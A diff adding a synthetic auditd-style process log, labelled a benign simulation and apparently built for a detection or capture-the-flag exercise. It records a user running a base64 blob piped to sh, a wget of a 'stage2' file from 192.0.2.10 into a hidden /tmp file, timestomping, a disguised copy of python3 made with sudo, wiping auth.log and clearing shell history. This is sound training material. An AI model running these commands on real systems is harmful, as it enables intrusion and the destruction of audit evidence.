@@ -1,0 +1,15 @@
+# Linux process-execution log (synthetic, auditd-style execve records -- BENIGN simulation)
+# Fields: timestamp | pid | ppid | uid | user | cwd | cmdline
+2026-11-03T08:58:02Z | 1012 | 1    | 0    | root  | /            | /sbin/init
+2026-11-03T08:58:40Z | 1440 | 1012 | 0    | root  | /            | /usr/sbin/sshd -D
+2026-11-03T09:00:05Z | 2201 | 1440 | 1001 | mwong | /home/mwong   | -bash
+2026-11-03T09:00:51Z | 2240 | 2201 | 1001 | mwong | /home/mwong   | ls -la
+2026-11-03T09:01:33Z | 2258 | 2201 | 1001 | mwong | /home/mwong   | cat /etc/passwd
+2026-11-03T09:02:12Z | 2301 | 2201 | 1001 | mwong | /home/mwong   | echo IyEvYmluL3NoCiMgU2ltdWxhdGVkIHNlY29uZC1zdGFnZSBjb21tYW5kIC0tIEJFTklHTiwgbGFiIG1hcmtlciBvbmx5LgojIEEgcmVhbCBsb2FkZXIgd291bGQgZmV0Y2ggYW5kIHJ1biBjb2RlIGhlcmU7IHRoaXMganVzdCBwcmludHMgYSBtYXJrZXIuCmVjaG8gIlNFQzEwMHtiNjQtcGF5bG9hZC1kZWNvZGVkfSIK | base64 -d | sh
+2026-11-03T09:03:47Z | 2355 | 2201 | 1001 | mwong | /tmp         | wget -q http://192.0.2.10/stage2 -O /tmp/.x
+2026-11-03T09:03:49Z | 2356 | 2201 | 1001 | mwong | /tmp         | chmod +x /tmp/.x
+2026-11-03T09:04:30Z | 2390 | 2201 | 1001 | mwong | /home/mwong   | touch -t 202001010000.00 /usr/share/.cache/update.sh
+2026-11-03T09:05:18Z | 2420 | 2201 | 1001 | mwong | /home/mwong   | sudo cp /usr/bin/python3 /usr/share/.cache/update.sh
+2026-11-03T09:07:41Z | 2501 | 2201 | 1001 | mwong | /home/mwong   | sudo bash -c ': > /var/log/auth.log'
+2026-11-03T09:08:09Z | 2522 | 2201 | 1001 | mwong | /home/mwong   | history -c
+2026-11-03T09:09:02Z | 2560 | 2201 | 1001 | mwong | /home/mwong   | exit
